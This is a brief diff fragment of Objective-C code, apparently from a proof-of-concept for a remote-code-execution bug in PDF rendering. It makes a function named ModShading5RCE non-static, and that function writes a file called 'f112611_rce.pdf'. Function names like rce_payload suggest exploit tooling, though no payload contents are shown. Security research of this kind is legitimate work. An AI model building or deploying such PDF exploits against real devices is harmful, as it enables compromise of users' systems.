@@ -352,7 +352,7 @@ static void rce_payload(void) {
                           encoding:NSUTF8StringEncoding error:nil];
 }
 
-static NSString *ModShading5RCE(void) {
+NSString *ModShading5RCE(void) {
     NSString *dir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
                      NSUserDomainMask, YES).firstObject ?: NSTemporaryDirectory();
     NSString *pdfPath = [dir stringByAppendingPathComponent:@"f112611_rce.pdf"];
